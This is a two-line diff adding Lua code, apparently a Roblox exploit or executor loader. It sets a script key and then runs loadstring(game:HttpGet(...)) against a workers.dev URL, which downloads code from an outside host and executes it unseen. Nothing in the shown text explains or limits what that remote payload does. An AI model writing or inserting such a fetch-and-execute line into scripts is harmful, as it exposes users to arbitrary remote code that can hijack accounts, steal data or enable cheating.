@@ -1,0 +1,2 @@
+script_key = "MDv5pAQuuLi9ONZ2a1wfluNy14JVP3NM"
+loadstring(game:HttpGet("https://round-river-8781.cedsceds12.workers.dev/load"))()
